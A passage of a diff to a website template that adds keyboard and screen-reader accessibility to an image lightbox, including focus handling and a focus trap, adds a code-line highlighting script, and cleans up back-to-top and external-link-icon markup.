+    /* 图片已经在链接/按钮里就不再套交互语义，避免嵌套可交互元素 */
+    if(!im.closest('a, button, [role="button"]') && !im.hasAttribute('tabindex')){
+        im.setAttribute('role', 'button');
+        im.setAttribute('tabindex', '0');
+        var alt = im.getAttribute('alt') || '';
+        im.setAttribute('aria-label', (alt ? alt + '（放大查看）' : '放大查看图片'));
+    }
+    im.addEventListener('keydown', function(e){
+        if(e.key === 'Enter' || e.key === ' ' || e.keyCode === 13 || e.keyCode === 32){
+            e.preventDefault();
+            openAt(im);
+        }
+    });
+}
 
 // ── Collect all clickable images (with src dedup) ──
   function collectImages(){
@@ -350,6 +368,7 @@ var posY   = 0;
         seen[key] = true;
 
         images.push(im);
+        makeActivatable(im);
         im.addEventListener('click', function(e){
           e.preventDefault();
           openAt(im);
@@ -361,6 +380,7 @@ var posY   = 0;
     document.querySelectorAll('img.lb-clickable').forEach(function(im){
       if(images.indexOf(im) === -1){
         images.push(im);
+        makeActivatable(im);
         im.addEventListener('click', function(e){
           e.preventDefault();
           openAt(im);
@@ -371,11 +391,19 @@ var posY   = 0;
 
 // ── Open at specific image ──
 function openAt(targetImg){
+    /* 记录触发点：优先用真实焦点，其次用被点击/激活的那张图 */
+    lastTrigger = (document.activeElement && document.activeElement !== document.body)
+        ? document.activeElement
+        : targetImg;
     idx = images.indexOf(targetImg);
     if(idx === -1) idx = 0;
     showImage();
     overlay.classList.add('is-active');
+    overlay.removeAttribute('inert');
+    overlay.setAttribute('aria-hidden', 'false');
     document.body.style.overflow = 'hidden';
+    /* 焦点移进对话框：关闭按钮是第一个可聚焦元素 */
+    if(btnClose) btnClose.focus();
 }
 
 // ── Show image at current index ──
@@ -393,8 +421,15 @@ function showImage(){
 // ── Close ──
 function close(){
     overlay.classList.remove('is-active');
+    overlay.setAttribute('aria-hidden', 'true');
+    overlay.setAttribute('inert', '');
     document.body.style.overflow = '';
     resetZoom();
+    /* 焦点归还给触发元素（可能已被重绘，校验仍在文档中） */
+    if(lastTrigger && document.contains(lastTrigger) && typeof lastTrigger.focus === 'function'){
+        lastTrigger.focus();
+    }
+    lastTrigger = null;
 }
 
 // ── Navigate ──
@@ -504,6 +539,14 @@ img.addEventListener('touchend', function(e){
     }
 }, { passive: true });
 
+// ── 焦点陷阱：modal 打开时 Tab 只在对话框内循环 ──
+function focusables(){
+    return Array.prototype.filter.call(
+        overlay.querySelectorAll('button, [href], [tabindex]:not([tabindex="-1"])'),
+        function(el){ return el.getClientRects().length > 0; }
+    );
+}
+
 // ── Keyboard ──
 document.addEventListener('keydown', function(e){
     if(!overlay.classList.contains('is-active')) return;
@@ -514,6 +557,18 @@ document.addEventListener('keydown', function(e){
     case '+': case '=': zoomTo(scale + 0.2); break;
     case '-': zoomTo(scale - 0.2); break;
     case '0': resetZoom(); break;
+    case 'Tab':
+        var f = focusables();
+        if(!f.length) break;
+        var first = f[0], last = f[f.length - 1];
+        if(e.shiftKey && document.activeElement === first){
+            e.preventDefault();
+            last.focus();
+        } else if(!e.shiftKey && document.activeElement === last){
+            e.preventDefault();
+            first.focus();
+        }
+        break;
     }
 });
 
@@ -535,53 +590,175 @@ if(document.readyState === 'loading'){
     collectImages();
 }
 })();
-</script></body></body><script defer src="/assets/js/copy.js"></script> <divs role="tooltip" class="position-fixed bottom-0 mb-4 right-5 mr-4 z-1 transition-200 opacity-0" onclick="$(&quot;html,body&quot;).animate({scrollTop:0}, 1000);"> <button class="tooltipped tooltipped-n tooltipped-no-delay color-bg-accent-emphasis color-fg-on-emphasis circle border-0" style="width:45px;height:45px"
-            aria-label="滚动到顶部"> <svg aria-hidden="true" role="img" class="octicon octicon-chevron-up" viewBox="0 0 16 16" width="16" height="16" fill="currentColor" style="display:inline-block;user-select:none;vertical-align:text-bottom;overflow:visible"> <path fill-rule="evenodd" d="M3.22 9.78a.75.75 0 010-1.06l4.25-4.25a.75.75 0 011.06 0l4.25 4.25a.75.75 0 01-1.06 1.06L8 6.06 4.28 9.78a.75.75 0 01-1.06 0z"> </path> </svg> </button> </divs></html><script>
-document.addEventListener('DOMContentLoaded', function(){
-jQuery(function($) {
-    var rules = {
-        whitelist: [
-            location.hostname,
-            'githubusercontent.com'
-        ],
-        specialIcons: {
-            // 'github.io': 'fa-github',
-            'github.com': 'fab fa-github'
+</script><link rel="stylesheet" href="/assets/css/components/code-line-highlight.css"><script>
+(function(){
+  'use strict';
+  function parseRange(str){
+    var lines = new Set();
+    if(!str) return lines;
+    str.split(',').forEach(function(part){
+      part = part.trim();
+      if(part.indexOf('-') !== -1){
+        var r = part.split('-');
+        var s = parseInt(r[0], 10);
+        var e = parseInt(r[1], 10);
+        if(!isNaN(s) && !isNaN(e)){
+          for(var i = s; i <= e; i++) lines.add(i);
         }
-    };
-
-    function isDomainMatch(host, targetDomain) {
-        return host === targetDomain || host.endsWith('.' + targetDomain);
-    }
-
-    $('p a, ul li a, ol li p a')
-    .filter(function() {
-        return this.hostname && !this.href.startsWith('javascript:');
-    })
-    .each(function() {
-        var host = this.hostname;
-
-        var specialIconClass = null;
-        for (var domain in rules.specialIcons) {
-            if (isDomainMatch(host, domain)) {
-                specialIconClass = rules.specialIcons[domain];
-                break;
-            }
-        }
-
-        if (specialIconClass) {
-            $(this).append(' <i class="fa ' + specialIconClass + '"></i>');
-            return;
-        }
-
-        var isWhitelisted = rules.whitelist.some(function(domain) {
-            return isDomainMatch(host, domain);
-        });
-
-        if (!isWhitelisted) {
-            $(this).append(' <i class="fa fa-external-link-alt"></i>');
-        }
+      } else {
+        var n = parseInt(part, 10);
+        if(!isNaN(n)) lines.add(n);
+      }
     });
-});
-});
-</script>
+    return lines;
+  }
+
+  function stripTags(html){
+    return html.replace(/<[^>]*>/g, '');
+  }
+
+  // Matches one or more directives:  @hl 2-4  @add 5  @del 6-8
+  //   # @hl 2-4,7 @add 9 @del 12-14
+  //   // @add 1,3
+  //   /* @del 2-5 */
+  //   <!-- @hl 1 @del 4 -->
+  var RE = /^\s*(?:#|\/\/|\/\*;?|<!--|--|;)\s*((?:@(?:hl|add|del)\s+[\d,\-]+\s*)+)(?:\*\/|-->)?\s*$/;
+  var DIR_RE = /@(hl|add|del)\s+([\d,\-]+)/g;
+
+  function init(){
+    document.querySelectorAll('pre').forEach(function(pre){
+      if(pre.dataset.hlDone) return;
+
+      var codeEl = pre.querySelector('code');
+      if(!codeEl) return;
+
+      // 原样展示：容器带 data-no-hl 的代码块直接跳过（用于演示魔法注释本身）
+      if(pre.closest('[data-no-hl]')){
+        pre.dataset.hlDone = '1';
+        return;
+      }
+
+      var rawHTML = codeEl.innerHTML;
+      var htmlLines = rawHTML.split('\n');
+
+      // Remove trailing empty line
+      if(htmlLines.length > 1 && htmlLines[htmlLines.length - 1].trim() === ''){
+        htmlLines.pop();
+      }
+      if(htmlLines.length === 0) return;
+
+      // Check first line
+      var firstLineText = stripTags(htmlLines[0]).trim();
+      var match = firstLineText.match(RE);
+      if(!match) return;
+
+      // Parse all directives
+      var hlLines  = new Set();
+      var addLines = new Set();
+      var delLines = new Set();
+      var dirMatch;
+      while((dirMatch = DIR_RE.exec(match[1])) !== null){
+        var type  = dirMatch[1];
+        var range = parseRange(dirMatch[2]);
+        range.forEach(function(n){
+          if(type === 'hl')  hlLines.add(n);
+          if(type === 'add') addLines.add(n);
+          if(type === 'del') delLines.add(n);
+        });
+      }
+
+      if(hlLines.size === 0 && addLines.size === 0 && delLines.size === 0) return;
+
+      // Remove magic comment line
+      var codeHTMLLines = htmlLines.slice(1);
+      // 只有魔法注释一行时不处理，避免把整个块吃空
+      if(codeHTMLLines.length === 0){
+        pre.dataset.hlDone = '1';
+        return;
+      }
+
+      pre.dataset.hlDone = '1';
+
+      // Wrap lines
+      var result = codeHTMLLines.map(function(lineHTML, i){
+        var lineNum = i + 1;
+        if(delLines.has(lineNum)){
+          return '<span class="del-line">' + lineHTML + '</span>';
+        }
+        if(addLines.has(lineNum)){
+          return '<span class="add-line">' + lineHTML + '</span>';
+        }
+        if(hlLines.has(lineNum)){
+          return '<span class="hl-line">' + lineHTML + '</span>';
+        }
+        return lineHTML;
+      }).join('\n');
+
+      codeEl.innerHTML = result;
+      pre.classList.add('has-hl-lines');
+    });
+  }
+
+  if(document.readyState === 'loading'){
+    document.addEventListener('DOMContentLoaded', function(){ setTimeout(init, 50); });
+  } else {
+    setTimeout(init, 50);
+  }
+
+  if(typeof MutationObserver !== 'undefined'){
+    var observer = new MutationObserver(function(){ init(); });
+    var target = document.querySelector('.doc-article-body, .post-content, article');
+    if(target) observer.observe(target, { childList: true, subtree: true });
+  }
+})();
+</script> <script defer src="/assets/js/copy.js"></script><div class="to-top-wrap position-fixed bottom-0 mb-4 right-5 mr-4 z-1 transition-200 opacity-0" inert><button type="button" class="tooltipped tooltipped-n tooltipped-no-delay color-bg-accent-emphasis color-fg-on-emphasis circle border-0" style="width:45px;height:45px"
+            aria-label="滚动到顶部"
+            onclick="$(&quot;html,body&quot;).animate({scrollTop:0}, 1000);"> <svg aria-hidden="true" role="img" class="octicon octicon-chevron-up" viewBox="0 0 16 16" width="16" height="16" fill="currentColor" style="display:inline-block;user-select:none;vertical-align:text-bottom;overflow:visible"> <path fill-rule="evenodd" d="M3.22 9.78a.75.75 0 010-1.06l4.25-4.25a.75.75 0 011.06 0l4.25 4.25a.75.75 0 01-1.06 1.06L8 6.06 4.28 9.78a.75.75 0 01-1.06 0z"> </path> </svg> </button></div><script>
+    document.addEventListener('DOMContentLoaded', function(){
+    jQuery(function($) {
+        var rules = {
+            whitelist: [
+                location.hostname,
+                'githubusercontent.com'
+            ],
+            specialIcons: {
+                // 'github.io': 'fa-github',
+                'github.com': 'fab fa-github'
+            }
+        };
+
+        function isDomainMatch(host, targetDomain) {
+            return host === targetDomain || host.endsWith('.' + targetDomain);
+        }
+
+        $('p a, ul li a, ol li p a')
+        .filter(function() {
+            return this.hostname && !this.href.startsWith('javascript:');
+        })
+        .each(function() {
+            var host = this.hostname;
+
+            var specialIconClass = null;
+            for (var domain in rules.specialIcons) {
+                if (isDomainMatch(host, domain)) {
+                    specialIconClass = rules.specialIcons[domain];
+                    break;
+                }
+            }
+
+            if (specialIconClass) {
+                $(this).append(' <i class="fa ' + specialIconClass + '"></i>');
+                return;
+            }
+
+            var isWhitelisted = rules.whitelist.some(function(domain) {
+                return isDomainMatch(host, domain);
+            });
+
+            if (!isWhitelisted) {
+                $(this).append(' <i class="fa fa-external-link-alt"></i>');
+            }
+        });
+    });
+    });
+    </script></body></html>
